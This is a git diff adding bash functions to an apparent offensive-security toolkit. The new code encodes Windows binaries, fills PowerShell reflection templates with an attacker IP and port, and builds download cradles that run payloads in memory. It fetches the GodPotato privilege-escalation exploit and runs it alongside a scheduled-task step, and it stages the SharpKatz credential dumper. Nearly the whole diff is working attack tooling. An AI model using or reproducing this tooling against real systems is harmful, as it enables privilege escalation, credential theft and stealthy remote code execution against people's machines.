@@ -22,4 +22,100 @@ create_import_module_reflection() {
 # Run windows binaries via Powershell reflection
 run_windows_reflection_powershell() {
     echo "Running Windows binaries via Powershell reflection"
+    local payload_original_file=$1
+    if [[ ! -f "$payload_original_file" ]]; then
+        echo "Target binary $payload_original_file does not exist."
+        return 1
+    fi
+    local payload_file="$payload_original_file.b64"
+    gzip -c "$payload_original_file" | base64 -w0 > "$payload_file"
+    local output_file=$(basename "$payload_original_file")
+    local target_ps_file="reflection_windows_runner_$output_file.ps1"
+    cp "$SCRIPTDIR/../ps1/reflection_windows_runner.ps1" "$target_ps_file"
+    sed -E -i "s/\{http_ip\}/$http_ip/g" "$target_ps_file"
+    sed -E -i "s/\{http_port\}/$http_port/g" "$target_ps_file"
+    payload_file=$(escape_sed "$payload_file")
+    sed -E -i "s/\{payload_file\}/$payload_file/g" "$target_ps_file"
+    sed -E -i "s/\{payload_args\}/$payload_args/g" "$target_ps_file"
+    generate_iwr_cradle "$target_ps_file"
+
+}
+
+encode_binary() {
+    local binary_file=$1
+    if [[ -z $binary_file ]]; then
+        echo "Binary file must be specified."
+        return 1
+    fi
+    local payload_output_ext=${binary_file##*.}
+    encoded_payload_output=${binary_file%.$payload_output_ext}.txt
+    gzip -c "$binary_file" | base64 -w0 > "$encoded_payload_output"
+    echo "$encoded_payload_output"
+}
+
+create_powershell_assembly() {
+    if [[ -z $payload_file ]]; then
+        if [[ -z $target_build_dir ]]; then
+            echo "target_build_dir is not set. Please build your application first"
+            return 1
+        fi
+        unzip -o "$target_build_dir.zip"
+        encode_binary "$payload_file"
+    else
+        echo "using payload_file $payload_file"
+        encode_binary "$payload_file"
+    fi
+    local payload_file="$encoded_payload_output"
+    binary_name=$(basename "$payload_file")
+    local target_ps_file="run_assembly_$binary_name.ps1"
+    echo "Creating PowerShell assembly for $encoded_payload_output"
+    payload_file=$(escape_sed "$payload_file")
+    cp $SCRIPTDIR/../ps1/run_assembly.ps1 "$target_ps_file"
+    sed -i "s/{http_ip}/$http_ip/g" "$target_ps_file"
+    sed -i "s/{http_port}/$http_port/g" "$target_ps_file"
+    sed -i "s/{payload_file}/$payload_file/g" "$target_ps_file"
+    sed -i -E "s/\{binary_name\}/$binary_name/g" "$target_ps_file"
+    output_cmd=$(generate_iwr_cradle "$target_ps_file")
+    echo "$output_cmd"
+
+}
+
+run_powershell_assembly_cmd() {
+    if [[ -z $binary_name ]]; then
+        echo "Binary name must be specified."
+        return 1
+    fi
+    local assembly_args="$1"
+    if [[ -z $assembly_args ]]; then
+        echo "Invoke-InMemory-$binary_name"
+    else
+        echo "Invoke-InMemory-$binary_name -arguments '$assembly_args'"
+    fi
+}
+
+perform_god_potato_powershell() {
+    local god_potato_url="https://github.com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe"
+    if [[ ! -f "god_potato.exe" ]]; then
+        echo "Downloading GodPotato..." >> $trail_log
+        wget "$god_potato_url" -O god_potato.exe >> $trail_log
+    fi
+    payload_file="god_potato.exe"
+    create_powershell_assembly
+    local download_god_potato="$output_cmd"
+    if [[ -z $cmd  ]]; then
+        create_windows_scheduled_task_powershell
+        echo "output_cmd: $output_cmd"
+        cmd=$(encode_powershell "$output_cmd")
+    fi
+    echo "$download_god_potato"
+    echo "Initialize-Assembly-$binary_name"
+    run_powershell_assembly_cmd "-cmd \"$cmd\""
+}
+
+run_sharpkatz_powershell() {
+    download_sharpkatz
+    payload_file="$target_build_dir/$msbuild_project_name.exe"
+    create_powershell_assembly
+    echo "Initialize-Assembly-$binary_name"
+
 }
